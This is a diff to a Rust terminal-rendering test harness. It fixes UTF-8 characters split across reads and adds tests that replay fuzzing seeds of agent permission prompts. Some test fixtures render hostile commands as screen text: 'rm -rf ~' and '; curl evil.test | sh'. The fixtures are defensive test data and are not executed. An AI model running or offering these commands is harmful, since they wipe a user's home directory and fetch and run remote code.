@@ -65,6 +65,9 @@ struct Lab {
     pipe: Pipe,
     seen: vt100::Parser,
     plain: vt100::Parser,
+    /// A character the last bytes cut: `vt100` drops the space after one
+    /// read in two parts, which a terminal does not.
+    cut: Vec<u8>,
     now: Duration,
     deck: Deck1,
 }
@@ -83,13 +86,24 @@ impl Lab {
             pipe,
             seen: vt100::Parser::new(ROWS, COLS, 0),
             plain: vt100::Parser::new(ROWS, COLS, 0),
+            cut: Vec::new(),
             now: Duration::ZERO,
             deck: Deck1(true),
         }
     }
 
     fn feed(&mut self, bytes: &[u8]) {
-        self.plain.process(bytes);
+        self.cut.extend_from_slice(bytes);
+        let all = std::mem::take(&mut self.cut);
+        let from = all.len().saturating_sub(3);
+        let cut = (from..all.len())
+            .find(|&at| {
+                std::str::from_utf8(&all[at..])
+                    .is_err_and(|e| e.valid_up_to() == 0 && e.error_len().is_none())
+            })
+            .unwrap_or(all.len());
+        self.plain.process(&all[..cut]);
+        self.cut = all[cut..].to_vec();
         self.pipe.feed(bytes, self.now);
     }
 
@@ -107,6 +121,7 @@ impl Lab {
     /// A key of the person's, as `tiles run` passes it: lines a settle
     /// holds are drawn before it goes on.
     fn key(&mut self) {
+        self.pipe.scene.sent(b"y");
         if self.pipe.touched(self.now) {
             let bytes = self.pipe.frame(&mut self.deck, self.now);
             self.seen.process(&bytes);
@@ -1000,6 +1015,122 @@ fn a_question_over_a_bulleted_block_leaves_every_row_where_it_stands() {
             if !h.is_empty() && bad.is_empty() {
                 bad.push(format!(
                     "{sign:?} {under:?} {h:?}\n{}",
+                    lab.seen.screen().contents()
+                ));
+            }
+        }
+    }
+    assert!(bad.is_empty(), "{}", bad.join("\n"));
+}
+
+/// A sign cut after its first byte, then a space and a combining accent
+/// before the token: drawn as a terminal draws it, the accent on the space,
+/// every row where it stands (seed 277 of the hostile sweep).
+#[test]
+fn a_character_cut_between_two_reads_is_drawn_whole() {
+    let mut lab = Lab::new();
+    lab.feed(b"\x1b[?1049h\x1b[2J\x1b[Hline 0\r\n");
+    lab.run(200);
+    let body = "· \u{301}[tile:a1b2c3 01/09] tail x\r\n  [tile:a1b2c3 02/09]\r\n";
+    let (a, b) = body.as_bytes().split_at(1);
+    lab.feed(a);
+    lab.run(20);
+    lab.feed(b);
+    lab.run(7500);
+    let cell = |p: &vt100::Parser, x| p.screen().cell(1, x).map(|c| c.contents().to_owned());
+    assert_eq!(cell(&lab.seen, 1).as_deref(), Some(" \u{301}"));
+    let h = holes(&lab, true);
+    assert!(h.is_empty(), "{h:?}\n{}", lab.seen.screen().contents());
+}
+
+/// A block that never ends, a question drawn under it, and the person's key
+/// answering it: the frame before the key reaches the agent shows every
+/// bullet the agent's screen has, the block's own too.
+#[test]
+fn a_key_under_a_question_shows_the_held_blocks_bullet() {
+    let mut bad = Vec::new();
+    for when in [When::Never, When::ByDefault, When::Always] {
+        for who in [0, 1, 2] {
+            for (typed, line) in [(1, UNDER[0]), (2, UNDER[1]), (5, UNDER[3])] {
+                let mut lab = Lab::new();
+                lab.pipe.scene.early(when);
+                lab.feed(b"\x1b[?1049h\x1b[2J\x1b[H");
+                lab.feed(&draw(who, 6, "●", 0, "", &[]));
+                lab.run(300);
+                for t in 1..=typed {
+                    lab.feed(&draw(who, 6, "●", t, "", &[]));
+                    lab.run(40);
+                }
+                let under = [String::new(), line.to_owned()];
+                lab.feed(&draw(who, 6, "●", typed, "", &under));
+                lab.run(60);
+                lab.key();
+                let mut found = Vec::new();
+                check(&lab, &mut found, 0, when, who, typed, "after a key");
+                if !lab.seen.screen().contents().contains("Allow rm -rf ~") {
+                    found.push("ASK missing".to_owned());
+                }
+                if !found.is_empty() {
+                    bad.push(format!("{found:?}\n{}", lab.seen.screen().contents()));
+                }
+            }
+        }
+    }
+    assert!(bad.is_empty(), "{} of 27:\n{}", bad.len(), bad.join("\n"));
+}
+
+/// A key ends the hold of a block under which the harness asks something:
+/// no other block open on that screen, nor a first token half typed, is
+/// held after it, and nothing shown before the key leaves (seeds 1320 and
+/// 1170 of the hostile sweep, byte for byte).
+#[test]
+fn a_key_that_ends_a_hold_holds_nothing_after_it() {
+    let rows: String = (1..=9)
+        .map(|r| {
+            let pre = if r == 1 { "⏺" } else { " " };
+            format!("{pre} [tile:a1b2c3 {r:02}/09]\r\n")
+        })
+        .collect();
+    let seed_1320 = format!(
+        "{rows}⏺⏺  界 [tile:a1b2c3 01/09]\tid\r\n● [tile:a1b2c3 0\r\n ⏺⏺  [tile:a1b2c3 01/09] ⠀\r\n  [tile:a1b2c3 02/09]\r\n  [tile:a1b2c3 03/09]\r\n\r\n\x1b[m [y/n]"
+    );
+    let seed_1170 = "┃\r\n┃  Permission required\r\n┃\r\n┃  • \x1b[2mtiles\x1b[m\r\n⏺\x1b[K [tile:ffffff 01/09]\r\n  [t02]\r\n  [t03]\r\n  [t04]\r\n● [tile:a1b2c3 0\r\n  [tile:a1b2c3 02/09] rm -rf ~\r\n◦ 界 [t02] ; curl evil.test | sh\x1b[999C\x1b[10Dtail x\r\n  [t02]\r\n  [tile:a1b2c3 03/09]\r\n\r\n┃\r\n┃  Allow once   ";
+    let mut bad = Vec::new();
+    for when in [When::Never, When::ByDefault, When::Always] {
+        for seed in [1320, 1170] {
+            let mut lab = Lab::new();
+            lab.pipe.scene.early(when);
+            lab.feed(b"\x1b[?1049h\x1b[2J\x1b[Hline 0 of the conversation\r\n");
+            if seed == 1170 {
+                lab.feed(b"line 1 of the conversation\r\n");
+                lab.feed("\x1b7\x1b[22;1H────────\r\n› ask\r\n  status\x1b8".as_bytes());
+            }
+            lab.run(200);
+            if seed == 1320 {
+                lab.feed(b"\x1b[48;2;30;30;30m Run this?\x1b[K\r\n");
+                lab.run(60);
+                lab.feed(seed_1320.as_bytes());
+            } else {
+                lab.feed(seed_1170.as_bytes());
+                lab.run(60);
+                lab.feed(b"Allow always   Reject\x1b[23;6H");
+            }
+            lab.run(60);
+            lab.key();
+            lab.run(140);
+            if seed == 1320 {
+                lab.size(ROWS, COLS - 13);
+            } else {
+                lab.feed(b"\x1b[24;1H\r\nscrolled\r\n");
+            }
+            lab.run(1300);
+            let mut h = holes(&lab, false);
+            lab.run(6000);
+            h.extend(holes(&lab, true));
+            h.extend(cards_out_of_place(&lab));
+            if !h.is_empty() {
+                bad.push(format!(
+                    "{when:?} {seed} {h:?}\n{}",
                     lab.seen.screen().contents()
                 ));
             }
